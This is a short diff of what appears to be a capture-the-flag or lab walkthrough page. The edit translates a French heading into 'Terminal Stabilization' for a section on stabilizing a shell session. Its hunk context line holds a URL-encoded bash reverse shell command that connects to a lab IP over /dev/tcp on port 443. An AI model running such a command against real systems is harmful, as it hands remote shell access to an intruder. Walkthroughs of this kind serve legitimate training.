@@ -165,7 +165,7 @@ bash -c "bash -i >%26 /dev/tcp/10.10.14.7/443 0>%261"
 
 <figure><img src="../../../.gitbook/assets/image (2573).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitement Terminal :
+#### Terminal Stabilization :
 
 In the terminal, we perform the following steps to stabilize the session:
 
